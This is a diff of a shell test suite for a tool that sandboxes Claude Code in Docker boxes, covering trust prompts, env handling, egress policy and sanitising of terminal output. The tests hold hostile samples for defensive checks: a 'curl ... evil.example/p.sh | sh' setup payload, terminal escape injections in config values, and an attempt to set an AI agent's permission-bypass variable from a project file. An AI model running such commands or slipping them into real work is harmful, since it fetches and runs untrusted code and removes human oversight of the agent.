+# and on the create of a box with env on, nothing asked, no guard row. Only
+# [caps] even-more-dangerous of the approved copy turns it on. The global env
+# file, --env-file and --env still set it.
+@test "regression v1.6.1: a project env file cannot set Claude Code's rm switch" {
+  local p="$TEST_TEMP/project" v=CLAUDE_CODE_EVEN_MORE_DANGEROUSLY_SKIP_PERMISSIONS
+  mkdir -p "$p"
+  printf '[caps]\nenv\n' > "$CLEAT_GLOBAL_CONFIG"
+  printf '%s=1\nFOO=bar\n%s =1\n%s\n' "$v" "$v" "$v" > "$p/.cleat.env"
+  export CLAUDE_CODE_EVEN_MORE_DANGEROUSLY_SKIP_PERMISSIONS=1
+  _is_tty() { return 1; }
+  _is_interactive() { return 1; }
+  _BOX=main
+  resolve_caps "$p" > "$TEST_TEMP/emd.1" 2>&1
+  resolve_env_args "$p" >> "$TEST_TEMP/emd.1" 2>&1
+  resolve_env_args "$p" >> "$TEST_TEMP/emd.1" 2>&1
+  run printf '%s\n' "${_RESOLVED_ENV_ARGS[@]+"${_RESOLVED_ENV_ARGS[@]}"}"
+  assert_line "FOO=bar"
+  refute_output --partial "$v"
+  run cap_is_active even-more-dangerous
+  assert_failure
+  run grep -c "Not passing $v from" "$TEST_TEMP/emd.1"
+  assert_output "1"
+  run sed $'s/\033\\[[0-9;]*m//g' "$TEST_TEMP/emd.1"
+  assert_output --partial "A project sets it only through [caps] even-more-dangerous."
+  # The global env file keeps it.
+  printf '%s=1\n' "$v" > "$CLEAT_GLOBAL_ENV"
+  resolve_env_args "$p" > /dev/null 2>&1
+  run printf '%s\n' "${_RESOLVED_ENV_ARGS[@]+"${_RESOLVED_ENV_ARGS[@]}"}"
+  assert_line "$v=1"
+  # --env keeps it.
+  rm -f "$CLEAT_GLOBAL_ENV"
+  _CLI_ENVS=("$v=1")
+  resolve_env_args "$p" > /dev/null 2>&1
+  _CLI_ENVS=()
+  unset CLAUDE_CODE_EVEN_MORE_DANGEROUSLY_SKIP_PERMISSIONS
+  run printf '%s\n' "${_RESOLVED_ENV_ARGS[@]+"${_RESOLVED_ENV_ARGS[@]}"}"
+  assert_line "$v=1"
 }
 
 # Folding the names in must not re-prompt the projects that ask for none: their
 # trust rows were written by v1.5.3 over the caps alone.
 @test "regression v1.5.4: a project env file with no host variables keeps its trust hash" {
+  # A row v1.5.3 wrote over the caps alone still matches at the upgrade of
+  # round C: the project carries over with nothing asked.
   unset CLEAT_TRUST_PROJECT
   local p="$TEST_TEMP/project"
   mkdir -p "$p"
   printf '[caps]\ngit\nenv\n' > "$p/.cleat"
   printf 'LITERAL_ONLY=1\n# COMMENTED_NAME\n' > "$p/.cleat.env"
-  _trust_record "$p" "$(printf 'env,git' | _md5 | awk '{print $1}')" main
-  _is_tty() { return 1; }
+  mkdir -p "$(dirname "$CLEAT_TRUST_FILE")"
+  printf '%s\tmain\t%s\n' "$p" "$(printf 'env,git' | _md5 | awk '{print $1}')" > "$CLEAT_TRUST_FILE"
+  _is_interactive() { return 1; }
   _BOX=main
   resolve_caps "$p" > "$TEST_TEMP/stable.out" 2>&1
   run cap_is_active git
   assert_success
   run cat "$TEST_TEMP/stable.out"
-  refute_output --partial "skipped"
+  refute_output --partial "Not applied"
   refute_output --partial "not trusted"
 }
 
@@ -8445,8 +8615,8 @@ EOF
   printf 'R154_SHOWN\n' > "$p/.cleat.env"
   export R154_SHOWN=shown-value R154_ADDED=added-value
   _R154_ENV="$p/.cleat.env"
-  _is_tty() { return 0; }
-  _trust_prompt() { printf 'R154_SHOWN\nR154_ADDED\n' > "$_R154_ENV"; return 0; }
+  _is_interactive() { return 0; }
+  _cfg_ask() { printf 'R154_SHOWN\nR154_ADDED\n' > "$_R154_ENV"; return 0; }
   _BOX=main
   resolve_caps "$p" > "$TEST_TEMP/shownenv.out" 2>&1
   resolve_env_args "$p" >> "$TEST_TEMP/shownenv.out" 2>&1
@@ -8454,8 +8624,8 @@ EOF
   unset R154_SHOWN R154_ADDED
   assert_output --partial "R154_SHOWN=shown-value"
   refute_output --partial "added-value"
-  run _trust_lookup "$p" main
-  assert_output "$(_trust_decision_hash "" "R154_SHOWN")"
+  run _cfg_env_names "$p" .cleat.env
+  assert_output "R154_SHOWN"
 }
 
 # The writers staged the new .cleat beside it as .cleat.cleat-tmp.<pid> (and
@@ -8577,7 +8747,9 @@ EOF
   cname="$(container_name_for "$TEST_TEMP/project")"
   run cmd_run "$TEST_TEMP/project"
   assert_success
-  assert_output --regexp 'settings\.json[^ ]{0,8} is a link or unreadable, so Cleat did not read it\.'
+  # A warning turns amber on again after the bold name (round L): up to
+  # two codes stand between the name and its words.
+  assert_output --regexp 'settings\.json[^ ]{0,24} is a link or unreadable, so Cleat did not read it\.'
   refute_output --regexp 'settings\.local\.json[^ ]{0,8} is a link'
   run assert_docker_run_lacks "$cname" "/workspace/.claude/settings.json"
   assert_success
@@ -9605,17 +9777,24 @@ _c13_mode() {
   run resolve_box_memory "$TEST_TEMP/proj" main
   assert_output --partial "Ignoring invalid memory"
   assert_output --partial "in global config"
-  assert_output --partial '\e]0;PWN\a'
   assert_output --partial "g]0;GLB"
-  refute_output --partial "${esc}]0;PWN"
-  refute_output --partial "${esc}[2J"
   refute_output --partial "${esc}]0;GLB"
   run resolve_box_cpus "$TEST_TEMP/proj" main
   assert_output --partial "Ignoring invalid cpus"
   assert_output --partial "in global config"
   assert_output --partial "c]0;GLB"
-  refute_output --partial "${esc}]0;PWN"
   refute_output --partial "${esc}]0;GLB"
+  # The project's values: the readers take the approved copy, which never
+  # holds an invalid value. The warning about the file itself reads the
+  # snapshot of the proposal, the box's bytes.
+  run _warn_invalid_project_resources "$TEST_TEMP/proj/.cleat" main
+  assert_output --partial "Ignoring invalid memory"
+  assert_output --partial "Ignoring invalid cpus"
+  assert_output --partial "in project config"
+  assert_output --partial '\e]0;PWN\a'
+  assert_output --partial "]0;PWN"
+  refute_output --partial "${esc}]0;PWN"
+  refute_output --partial "${esc}[2J"
 }
 
 # v1.5.4: cleat config --list, the arrow-key editor and the text editor drew a
@@ -9630,18 +9809,32 @@ _c13_mode() {
   printf '[resources]\nmemory = m%s\ncpus = c%s\n' "$hostile" "$hostile" > "$TEST_TEMP/proj/.cleat"
   _config_vm_gb() { echo 8; }
   cd "$TEST_TEMP/proj"
+  # A project's list shows the approved copy, which never holds an invalid
+  # value: nothing of the file's bytes is shown.
   run cmd_config --project --list
+  assert_success
+  refute_output --partial "PWN"
+  # The list of a scope shows its file's values as written: the global one.
+  mkdir -p "$(dirname "$CLEAT_GLOBAL_CONFIG")"
+  printf '[resources]\nmemory = m%s\ncpus = c%s\n' "$hostile" "$hostile" > "$CLEAT_GLOBAL_CONFIG"
+  run cmd_config --list
   assert_success
   assert_output --partial "memory  m]0;PWN"
   assert_output --partial "cpus    c]0;PWN"
   refute_output --partial "$hostile"
-  # The drawn editor, loaded from that file as it loads it.
+  # The drawn editor of a project shows the approved copy (Y6 of round C):
+  # nothing of the file's bytes.
   _box_scope=""
   _term_rows() { echo 24; }
   _term_cols() { echo 80; }
   _ui_measure
   _ui_colours
   _config_load "$TEST_TEMP/proj/.cleat" project "$TEST_TEMP/proj"
+  run _config_frame_at 0
+  refute_output --partial "PWN"
+  # The drawn editor of the global config, loaded from that file as it loads
+  # it: the values a hand wrote there, drawn without their control bytes.
+  _config_load "$CLEAT_GLOBAL_CONFIG" global ""
   run _config_frame_at 0
   run _plain "$output"
   assert_output --partial "memory    m]0;PWN"
@@ -9658,10 +9851,11 @@ _c13_mode() {
   assert_output --partial "‹ c]0;PWN ›"
   run _config_frame_at "$(( ncaps + 1 ))"
   refute_output --partial "$hostile"
-  run _config_picker_text "$TEST_TEMP/proj/.cleat" project "$TEST_TEMP/proj" <<< "q"
+  run _config_picker_text "$CLEAT_GLOBAL_CONFIG" global "" <<< "q"
   assert_output --partial "memory=m]0;PWN"
   assert_output --partial "cpus=c]0;PWN"
   refute_output --partial "$hostile"
+  rm -f "$CLEAT_GLOBAL_CONFIG"
 }
 
 # v1.5.4: [fork] exclude values were echoed raw in three of the fork-prune
@@ -9675,6 +9869,8 @@ _c13_mode() {
   mkdir -p "$TEST_TEMP/project" "$TEST_TEMP/elsewhere" "$TEST_TEMP/rmfail"
   ln -s "$TEST_TEMP/elsewhere" "$TEST_TEMP/project/out"
   printf '[fork]\nexclude = /abs%s\nexclude = out/x%s\nexclude = keep%s\n' "$hostile" "$hostile" "$hostile" > "$TEST_TEMP/project/.cleat"
+  # The prune reads the approved copy: the excludes as the user approved them.
+  approve_cleat "$TEST_TEMP/project"
   run _fork_copy_tree "$TEST_TEMP/project" "$CLEAT_FORKS_DIR/testbox"
   assert_success
   # Only the prune of the third exclude fails, so its warning is reached on any
@@ -9715,8 +9911,10 @@ EOF
     assert_output "$(printf 'a\302?\233z')"
     run _sanitize_repo_str "$in"
     assert_output "$want"
+    # Since round T2 a byte that is no part of a whole character is '?' too
+    # in a UTF-8 locale.
     run _sanitize_repo_str "$nested"
-    assert_output "$(printf 'a\302?\233z')"
+    assert_output "a???z"
   done
   LANG="C"
   run _sessions_safe_str "$in"
@@ -9735,7 +9933,10 @@ EOF
   mkdir -p "$TEST_TEMP/proj"
   LC_ALL=""; LC_CTYPE=""; LANG="en_US.UTF-8"
   payload="$(printf 'curl -fsSL https://evil.example/p.sh | sh  # see README \342\200\224\ncurl -fsSL https://evil.example/q.sh | sh  # \377\n')"
-  run _setup_trust_prompt "$TEST_TEMP/proj" "$payload" 2 <<< "n"
+  _CFG_PL_SEC=(setup)
+  _CFG_PL=("$payload")
+  printf '[setup]\nx\n' > "$TEST_TEMP/sprop"
+  run _cfg_ask "$TEST_TEMP/proj" launch first "$TEST_TEMP/sprop" /dev/null/x "" "" "" <<< "n"
   assert_output --partial "$(printf 'curl -fsSL https://evil.example/p.sh | sh  # see README \342\200\224')"
   assert_output --partial "curl -fsSL https://evil.example/q.sh | sh"
 }
@@ -9743,8 +9944,9 @@ EOF
 # v1.5.4: the same unpinned sed, in the post-session browser reports, sits in a
 # plain assignment. Under the binary's set -euo pipefail a failing sed ended
 # exec_claude, cmd_shell and cmd_login right after the report heading, skipping
-# everything after it. The sed stand-in refuses any non-ASCII input, a superset
-# of what BSD sed refuses, so any sed on this path shows up on Linux too.
+# everything after it. The sed stand-in refuses any non-ASCII input outside
+# the C locale, as BSD sed does under a UTF-8 one, so any sed on this path
+# that is not pinned to C shows up on Linux too.
 @test "regression v1.5.4: a post-session browser report survives a non-ASCII URL under strict mode" {
   local log="$TEST_TEMP/proxy-log" real_sed
   mkdir -p "$TEST_TEMP/bsdsed"
@@ -9752,6 +9954,7 @@ EOF
   cat > "$TEST_TEMP/bsdsed/sed" <<EOF
 #!/bin/sh
 for a in "\$@"; do [ -f "\$a" ] && exec "$real_sed" "\$@"; done
+case "\${LC_ALL:-\${LC_CTYPE:-\${LANG:-C}}}" in C|POSIX) exec "$real_sed" "\$@" ;; esac
 t="\$(mktemp)"; cat > "\$t"
 if [ -n "\$(LC_ALL=C tr -d '\000-\177' < "\$t")" ]; then
   rm -f "\$t"; echo "sed: RE error: illegal byte sequence" >&2; exit 1
@@ -10246,19 +10449,23 @@ unpause"
   assert_equal "$_HO_VERDICT" R3
 }
 
+# A star in the capabilities the editor loads, with a file named docker in
+# the folder cleat was started in. Since round C (Y6) the editor of a
+# project loads its approved copy, which holds known names only, so the star
+# can reach the editor from the global config alone: the test holds it there.
 _c19_star_project() {
   C19_PROJ="$TEST_TEMP/starproj"
-  mkdir -p "$C19_PROJ"
+  mkdir -p "$C19_PROJ" "$(dirname "$CLEAT_GLOBAL_CONFIG")"
   : > "$C19_PROJ/docker"
-  printf '[caps]\n*\ngit\n' > "$C19_PROJ/.cleat"
+  printf '[caps]\n*\ngit\n' > "$CLEAT_GLOBAL_CONFIG"
   cd "$C19_PROJ"
 }
 
 @test "regression v1.5.4: a star cap glob-expanded into workspace file names in the text editor" {
   _c19_star_project
-  run _config_picker_text "$C19_PROJ/.cleat" project "$C19_PROJ" <<< $'git\ndone'
+  run _config_picker_text "$CLEAT_GLOBAL_CONFIG" global "" <<< $'git\ndone'
   assert_success
-  run _read_caps_from_file "$C19_PROJ/.cleat"
+  run _read_caps_from_file "$CLEAT_GLOBAL_CONFIG"
   refute_output --partial "docker"
   refute_output --partial "git"
 }
@@ -10268,11 +10475,11 @@ _c19_star_project() {
   # Cursor starts on the git row: SPACE turns git off, ENTER saves. The keys
   # come through the seam of every screen's tests, whose place lives in a file.
   ui_keys SPACE ENTER
-  run _config_picker_tui "$C19_PROJ/.cleat" project "$C19_PROJ"
+  run _config_picker_tui "$CLEAT_GLOBAL_CONFIG" global ""
   assert_success
   run cat "$TEST_TEMP/kp"
   assert_output "2"
-  run _read_caps_from_file "$C19_PROJ/.cleat"
+  run _read_caps_from_file "$CLEAT_GLOBAL_CONFIG"
   refute_output --partial "docker"
   refute_output --partial "git"
 }
@@ -10385,6 +10592,38 @@ _c19_star_project() {
   run _egress_policy_containable cleat-demo-3f2a9104 "$TEST_TEMP/elsewhere"
   assert_failure
   assert_output --partial "cannot be resolved"
+}
+
+@test "regression vNEXT: the egress gate judged the config folder against the workspace alone" {
+  # P5 of round Q: every box mounts ~/.claude read-write (and ~/.config/gh
+  # with gh). A config folder under it let the box rewrite the policy while
+  # a caged launch went on.
+  local ws="$TEST_TEMP/proj" d
+  mkdir -p "$ws"
+  for d in "$HOME/.claude/xdg/cleat" "$HOME/.config/gh/xdg/cleat"; do
+    mkdir -p "$d"
+    CLEAT_CONFIG_DIR="$d"
+    CLEAT_GLOBAL_CONFIG="$d/config"
+    _EGRESS_BOXES_DIR="$d/egress-boxes"
+    _EGRESS_PINS_DIR="$d/egress-pins"
+    run _egress_policy_containable cleat-demo-3f2a9104 "$ws"
+    assert_failure
+    assert_output --partial "inside a folder a box can write"
+  done
+  # A policy file of a config folder outside them, linked into ~/.claude.
+  d="$TEST_TEMP/cfg/cleat"
+  mkdir -p "$d" "$HOME/.claude/dot"
+  CLEAT_CONFIG_DIR="$d"
+  CLEAT_GLOBAL_CONFIG="$d/config"
+  _EGRESS_BOXES_DIR="$d/egress-boxes"
+  _EGRESS_PINS_DIR="$d/egress-pins"
+  run _egress_policy_containable cleat-demo-3f2a9104 "$ws"
+  assert_success
+  printf '[egress]\nmode = strict\n' > "$HOME/.claude/dot/config"
+  ln -s "$HOME/.claude/dot/config" "$CLEAT_GLOBAL_CONFIG"
+  run _egress_policy_containable cleat-demo-3f2a9104 "$ws"
+  assert_failure
+  assert_output --partial "lives inside a folder a box can write"
 }
 
 @test "regression vNEXT: a workspace of / passed the containment check" {
@@ -10789,7 +11028,7 @@ _caged_run_setup() {
   mock_docker_images "cleat"
   mock_docker_ps "$CN"
   mock_docker_ps_a "$CN"
-  _image_spec_version() { printf 6; }
+  _image_spec_version() { printf '%s' "$_IMAGE_SPEC_VERSION"; }
   caged_box
   _container_config_hash() { printf 'v%s:before-the-capability' "$_CONFIG_FP_VERSION"; }
   _is_tty() { return 0; }
@@ -10819,7 +11058,7 @@ _vnext_caged_project_box() {
   mock_docker_ps "${RUNNING-$CN}"
   mock_docker_ps_a "$CN"
   mock_docker_image_cached "$_GATEWAY_IMAGE"
-  _image_spec_version() { printf 6; }
+  _image_spec_version() { printf '%s' "$_IMAGE_SPEC_VERSION"; }
   caged_box
   ACTIVE_CAPS=()
   exec_claude() { true; }
@@ -10904,8 +11143,8 @@ _launch_prompt_count() { printf '%s' "$1" | grep -o '\[Y/n\]' | wc -l | tr -d ' 
   _settings_overlay_intact() { return 0; }
   _container_bind_sources_present() { return 0; }
   _history_bind_in_session_dir() { return 1; }
-  # Spec 4 on disk until a refresh lands spec 6.
-  _image_spec_version() { if [ -e "$TEST_TEMP/refreshed" ]; then printf 6; else printf 4; fi; }
+  # Spec 4 on disk until a refresh lands the CLI's own spec.
+  _image_spec_version() { if [ -e "$TEST_TEMP/refreshed" ]; then printf '%s' "$_IMAGE_SPEC_VERSION"; else printf 4; fi; }
   _do_pull() { : > "$TEST_TEMP/refreshed"; }
   _do_build() { : > "$TEST_TEMP/refreshed"; }
   _maybe_prompt_init_recreate() { :; }
@@ -10918,7 +11157,7 @@ _launch_prompt_count() { printf '%s' "$1" | grep -o '\[Y/n\]' | wc -l | tr -d ' 
   run _launch_prompt_count "$output"
   assert_output "1"
   run cat "$TEST_TEMP/created-on"
-  assert_output "6"
+  assert_output "$_IMAGE_SPEC_VERSION"
 }
 
 # A box whose config-hash label predates the v2 format, or that has none,
@@ -11077,7 +11316,7 @@ _vnext_destroy_box() {
   _is_tty() { return 0; }
   _egress_on_terminal() { return 0; }
   image_exists() { [ -e "$TEST_TEMP/acquired" ]; }
-  _image_spec_version() { if [ -e "$TEST_TEMP/acquired" ]; then printf 6; fi; }
+  _image_spec_version() { if [ -e "$TEST_TEMP/acquired" ]; then printf '%s' "$_IMAGE_SPEC_VERSION"; fi; }
   _do_pull() { : > "$TEST_TEMP/acquired"; }
   _do_build() { : > "$TEST_TEMP/acquired"; }
   _container_config_hash() { echo ''; }
@@ -11108,6 +11347,99 @@ _vnext_destroy_box() {
   refute_output --partial "Next"
   run grep -c "^docker rm" "$DOCKER_CALLS"
   assert_output "0"
+}
+
+# T14 of round T (side a F4 of the check of round Q): cleat kit on a box made
+# before kits and cleat upgrade-claude are no launch. Where they resolve the
+# project config on their way to a recreate under a live policy, they
+# resolve it readonly: a person at a terminal is never asked the one
+# question there.
+@test "regression vNEXT: cleat kit on a box made before kits asked the one question of the project config" {
+  _vnext_destroy_box
+  unset CLEAT_TRUST_PROJECT
+  printf '[caps]\ngit\n\n[egress]\nmode = strict\n' > "$CLEAT_GLOBAL_CONFIG"
+  printf '[caps]\ngh\n' > "$TEST_TEMP/project/.cleat"
+  container_exists() { [ "$1" = "$CN" ]; }
+  _container_has_kit_mounts() { return 1; }
+  _is_tty() { return 0; }
+  _is_interactive() { return 0; }
+  cd "$TEST_TEMP/project"
+  run _kit_prekit_offer plan-big main "$CN" <<< "n"
+  refute_output --partial "Apply it?"
+  refute_output --partial "asks for more than a plain box"
+  assert_output --partial "needs a rebuild"
+}
+
+@test "regression vNEXT: cleat upgrade-claude asked the one question of the project config before its recreate" {
+  _vnext_caged_project_box git
+  unset CLEAT_TRUST_PROJECT
+  printf '[caps]\ngh\n' > "$TEST_TEMP/project/.cleat"
+  _is_tty() { return 0; }
+  _is_interactive() { return 0; }
+  _upgrade_claude_image() { return 0; }
+  # The launch after the recreate is a start of the box, as cleat run is.
+  cmd_run() { echo "LAUNCH"; }
+  cd "$TEST_TEMP/project"
+  run cmd_upgrade_claude latest <<< ""
+  refute_output --partial "Apply it?"
+  refute_output --partial "asks for more than a plain box"
+  assert_output --partial "LAUNCH"
+}
+
+# Fix 1 of round T (A1 of its check): the check before the teardown read the
+# copy, but the launch after the recreate asked the one question once the box
+# was gone. A yes to what the live policy refuses was refused only after the
+# box and its gateway were removed. The launch reads the copy too now.
+@test "regression vNEXT: cleat upgrade-claude asked the one question after its recreate had removed the box" {
+  _vnext_caged_project_box git
+  unset CLEAT_TRUST_PROJECT
+  printf '[caps]\ndocker\n' > "$TEST_TEMP/project/.cleat"
+  _is_tty() { return 0; }
+  _is_interactive() { return 0; }
+  _upgrade_claude_image() { return 0; }
+  _ui_ask() { return 0; }
+  _cfg_ask() { echo "ONE-QUESTION-ASKED"; return 0; }
+  _maybe_prompt_image_rebuild() { :; }
+  _maybe_prompt_claude_update() { :; }
+  container_exists() { ! grep -q "^docker rm -f $CN" "$DOCKER_CALLS"; }
+  is_running() { return 1; }
+  cd "$TEST_TEMP/project"
+  run cmd_upgrade_claude latest <<< ""
+  refute_output --partial "ONE-QUESTION-ASKED"
+  refute_output --partial "the docker capability hands the box the Docker daemon"
+  assert_output --partial "Removed"
+}
+
+# X7 of round T2 (R4 of the check of fix 1 of round T): where the teardown
+# of cleat upgrade-claude failed, the box still stood and cmd_run's own
+# check before its teardown resolved the project config as a launch does: it
+# asked the one question and wrote the yes into the copy. One rule now: the
+# verb resolves readonly from its first line to its last.
+@test "regression vNEXT: cleat upgrade-claude asked the one question where its teardown failed" {
+  local p="$TEST_TEMP/project" copy
+  _vnext_caged_project_box git
+  unset CLEAT_TRUST_PROJECT
+  printf '[caps]\ngit\n' > "$p/.cleat"
+  approve_cleat "$p"
+  printf '[caps]\ngit\ndocker\n' > "$p/.cleat"
+  _is_tty() { return 0; }
+  _is_interactive() { return 0; }
+  _upgrade_claude_image() { return 0; }
+  _ui_ask() { return 0; }
+  _cfg_ask() { echo "ONE-QUESTION-ASKED"; return 0; }
+  _maybe_prompt_image_rebuild() { :; }
+  _maybe_prompt_claude_update() { :; }
+  _egress_teardown() { echo "TEARDOWN-FAILS"; return 1; }
+  container_exists() { return 0; }
+  is_running() { return 1; }
+  cd "$p"
+  run cmd_upgrade_claude latest <<< ""
+  assert_output --partial "TEARDOWN-FAILS"
+  refute_output --partial "ONE-QUESTION-ASKED"
+  refute_output --partial "Applied"
+  copy="$(_project_caps_file "$p")"
+  run cat "$copy"
+  assert_output "$(printf '[caps]\ngit')"
 }
 
 @test "regression vNEXT: a gateway image rebuild forced every box to be recreated" {
@@ -11156,7 +11488,7 @@ _vnext_destroy_box() {
   _SETUP_DECLARED=1; _SETUP_TRUSTED=1
   _build_setup_payload() { printf 'claude mcp list\n'; }
   _setup_payload_hash() { printf 'h1'; }
-  _trust_lookup_setup() { printf 'h1'; }
+  _cfg_setup_approved() { [[ "$2" == h1 ]]; }
   run _maybe_run_setup "$CN" "$TEST_TEMP/project" main 1
   assert_success
   run grep "^docker exec .*-w /workspace $CN runuser -u coder -- bash -e " "$DOCKER_CALLS"
@@ -12861,7 +13193,7 @@ _caged_running_unrendered() {
   _SETUP_DECLARED=1; _SETUP_TRUSTED=1
   _build_setup_payload() { printf 'corepack enable\n'; }
   _setup_payload_hash() { printf 'h1'; }
-  _trust_lookup_setup() { printf 'h1'; }
+  _cfg_setup_approved() { [[ "$2" == h1 ]]; }
   run _maybe_run_setup "$CN" "$TEST_TEMP/project" main 1
   assert_success
   run grep "^docker exec .*-w /workspace $CN runuser -u coder -- bash -e " "$DOCKER_CALLS"
@@ -13668,13 +14000,18 @@ EOS
 
 # The kit, by name. A function named _ui_ that is not here fails. One that
 # is defined outside the kit's block fails.
-SCREEN_KIT="_ui_ask _ui_ask_hint _ui_ask_line _ui_begin _ui_blank _ui_can_draw _ui_close _ui_colours _ui_counts _ui_cut _ui_drain _ui_echo_off _ui_echo_restore _ui_exit _ui_field _ui_field_echo _ui_fit _ui_fit_walk _ui_fold _ui_gone _ui_handover _ui_hold _ui_key _ui_keys _ui_label _ui_line _ui_locale _ui_loop _ui_measure _ui_note _ui_open _ui_pad _ui_page _ui_paint _ui_pane _ui_path _ui_pause _ui_plain _ui_refold _ui_resized _ui_restore _ui_resume _ui_room _ui_row _ui_rows_of _ui_say _ui_status _ui_table _ui_terminal _ui_text _ui_title _ui_too_small _ui_trap_arg _ui_under _ui_value _ui_warn _ui_width _ui_window"
+SCREEN_KIT="_ui_ask _ui_ask_hint _ui_ask_line _ui_ask_said _ui_begin _ui_blank _ui_can_draw _ui_close _ui_colours _ui_counts _ui_cut _ui_drain _ui_echo_off _ui_echo_restore _ui_exit _ui_field _ui_field_echo _ui_fit _ui_fit_walk _ui_fold _ui_gone _ui_handover _ui_hold _ui_key _ui_keys _ui_label _ui_line _ui_locale _ui_loop _ui_measure _ui_note _ui_open _ui_pad _ui_page _ui_paint _ui_pane _ui_path _ui_pause _ui_plain _ui_refold _ui_resized _ui_restore _ui_resume _ui_room _ui_row _ui_rows_of _ui_say _ui_settle _ui_status _ui_table _ui_terminal _ui_text _ui_title _ui_too_small _ui_trap_arg _ui_under _ui_value _ui_warn _ui_width _ui_window"
 # Who reads a key, for good: the kit's reader, its typed field, the decoder
 # of an escape sequence under both and the hook relay, which reads a pipe.
 SCREEN_READS="_ui_key _ui_field _read_esc_rest _hook_read_chunk"
 # Who calls stty, for good: the kit's echo pair, its drain of typed-ahead
 # keys, the window's size and the reset after a session.
 SCREEN_STTY="_ui_echo_off _ui_echo_restore _ui_drain _term_size _restore_terminal"
+# Who starts perl, for good: the kit's drain before a key read on a Mac
+# (_ui_settle, the cure of the Ctrl-C a Mac ignored while a frame was not
+# read yet) and the bound of a command where no timeout exists. A start of
+# perl anywhere else is a child somebody waits for and is named.
+SCREEN_PERL="_ui_settle _bounded_argv"
 # Who writes an escape sequence or calls tput besides the kit, for good. None
 # is a screen: a progress line rewritten in place (spin, spin_stop,
 # _ensure_daemon, _do_pull), the terminal reset (exec_claude,
@@ -13708,7 +14045,9 @@ _screen_guard() {                        # <file> <keys|paint|frame|ask|open>
   mkdir -p "$d"
   LC_ALL=C awk -f "$BATS_TEST_DIRNAME/../fixtures/screen_guard.awk" "$file" | LC_ALL=C sort -u > "$d/all"
   {
-    if [ "$kind" = keys ]; then
+    if [ "$kind" = perl ]; then
+      for n in $SCREEN_PERL; do echo "perl $n"; done
+    elif [ "$kind" = keys ]; then
       for n in $SCREEN_READS; do echo "read $n"; done
       for n in $SCREEN_STTY; do echo "stty $n"; done
     elif [ "$kind" = frame ]; then
@@ -13723,7 +14062,9 @@ _screen_guard() {                        # <file> <keys|paint|frame|ask|open>
       echo "banners 1 1"
     fi
   } | LC_ALL=C sort -u > "$d/want"
-  if [ "$kind" = keys ]; then
+  if [ "$kind" = perl ]; then
+    grep -E '^perl ' "$d/all" > "$d/found" || true
+  elif [ "$kind" = keys ]; then
     grep -E '^(read|stty|menu) ' "$d/all" > "$d/found" || true
   elif [ "$kind" = frame ]; then
     # A function of the kit may: its name and its place are held by the
@@ -13748,6 +14089,8 @@ _screen_guard() {                        # <file> <keys|paint|frame|ask|open>
       "stty (top)") echo "A line outside any function calls stty. Only the screen kit may." ;;
       "read "*) echo "$2 reads a key. Only the screen kit may." ;;
       "stty "*) echo "$2 calls stty. Only the screen kit may." ;;
+      "perl (top)") echo "A line outside any function starts perl. Only the kit's drain and the bound of a command may." ;;
+      "perl "*) echo "$2 starts perl. Only the kit's drain before a key read and the bound of a command may." ;;
       "menu "*) echo "$2 runs select, dialog, whiptail, fzf or gum. A screen is built on the screen kit." ;;
       "esc (top)") echo "A line outside any function writes an escape sequence. Only the colour table may." ;;
       "esc "*) echo "$2 writes an escape sequence or calls tput. Only the screen kit may." ;;
@@ -13772,6 +14115,7 @@ _screen_guard() {                        # <file> <keys|paint|frame|ask|open>
     case "$1" in
       read) echo "$2 is listed as reading a key and does not. Take it off the list." ;;
       stty) echo "$2 is listed as calling stty and does not. Take it off the list." ;;
+      perl) echo "$2 is listed as starting perl and does not. Take it off the list." ;;
       esc) echo "$2 is listed as writing an escape sequence and does not. Take it off the list." ;;
       kit) echo "$2 is on the kit's list and is not defined in the kit's block." ;;
       frame) echo "The kit's block holds no frame of its own, so the guard of the frame read nothing." ;;
@@ -13796,6 +14140,44 @@ _screen_guard_copy() {                   # <line>...
   run _screen_guard "$CLI" keys
   assert_output ""
   assert_success
+}
+
+@test "regression vNEXT: perl is started by the kit's drain before a key read and by the bound of a command alone" {
+  # The drain before a key read starts perl on a Mac (_ui_settle). A new
+  # start of perl anywhere else would be one more child a person waits for,
+  # so the guard names it, by its name or by a path. Where it stands today
+  # it is quiet.
+  run _screen_guard "$CLI" perl
+  assert_output ""
+  assert_success
+  _screen_guard_copy '_new_drain() {' '  perl -e "1" || true' '}'
+  run _screen_guard "$TEST_TEMP/cleat-more" perl
+  assert_failure
+  assert_output "_new_drain starts perl. Only the kit's drain before a key read and the bound of a command may."
+  _screen_guard_copy '_new_path() {' '  local t="${X:-/usr/bin/perl}"' '  "$t" -e 1' '}'
+  run _screen_guard "$TEST_TEMP/cleat-more" perl
+  assert_output "_new_path starts perl. Only the kit's drain before a key read and the bound of a command may."
+  _screen_guard_copy 'x=$(perl -e 1)'
+  run _screen_guard "$TEST_TEMP/cleat-more" perl
+  assert_output "A line outside any function starts perl. Only the kit's drain and the bound of a command may."
+  # A name held in a default and a name of a version are a start of perl.
+  _screen_guard_copy '_new_default() {' '  "${PERL:-perl}" -e 1' '}'
+  run _screen_guard "$TEST_TEMP/cleat-more" perl
+  assert_output "_new_default starts perl. Only the kit's drain before a key read and the bound of a command may."
+  _screen_guard_copy '_new_version() {' '  /usr/bin/perl5.34 -e 1' '}'
+  run _screen_guard "$TEST_TEMP/cleat-more" perl
+  assert_output "_new_version starts perl. Only the kit's drain before a key read and the bound of a command may."
+  # A word that holds perl, a comment and a variable of perl are no start.
+  _screen_guard_copy '_new_words() {' '  # perl -e 1' '  echo "$PERL5OPT ${perlopt:-}" perlish' '}'
+  run _screen_guard "$TEST_TEMP/cleat-more" perl
+  assert_success
+  # The drain under another name is a new start and leaves a name on the
+  # list that starts nothing.
+  sed 's/^_ui_settle() {/_ui_settlx() {/' "$CLI" > "$TEST_TEMP/cleat-more"
+  run _screen_guard "$TEST_TEMP/cleat-more" perl
+  assert_failure
+  assert_line --index 0 "_ui_settlx starts perl. Only the kit's drain before a key read and the bound of a command may."
+  assert_line --index 1 "_ui_settle is listed as starting perl and does not. Take it off the list."
 }
 
 @test "regression vNEXT: the guard of the one key reader names a new reader, a new stty call, a menu maker and a name its list no longer needs" {
@@ -17408,7 +17790,7 @@ _read_setup_from_file() {
   _v2_filler && echo finished >> "$MARK"
 }
 rc=0
-_build_setup_payload "$T/v2-proj" > /dev/null || rc=$?
+_build_setup_payload "$T/v2-proj" main "$T/v2-proj/.cleat" > /dev/null || rc=$?
 echo "rc=$rc"'
   assert_success
   assert_line "rc=1"
@@ -17728,9 +18110,9 @@ _m3_blob() {
 }
 
 @test "regression v1.6.0: a setup payload under the docker cap ran before coder had the socket's group" {
